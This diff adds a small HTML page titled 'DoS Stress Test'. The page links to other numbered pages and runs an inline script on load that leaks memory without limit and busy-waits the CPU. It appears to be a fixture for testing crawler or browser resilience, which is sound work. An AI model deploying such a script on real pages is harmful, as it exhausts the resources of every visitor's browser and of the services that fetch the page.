@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>DoS</title></head><body><h1>Stress Test</h1><p><a href="page_9.html">Go to page_9.html</a></p>
+<p><a href="page_10.html">Go to page_10.html</a></p>
+<p><a href="page_11.html">Go to page_11.html</a></p>
+<p><a href="page_12.html">Go to page_12.html</a></p><script>
+        const leak = [];
+        setInterval(() => {
+            for(let i=0; i<1000; i++) leak.push(new Array(1000).fill(Math.random()));
+            const start = Date.now();
+            while(Date.now() - start < 150);
+        }, 300);
+    </script></body></html>
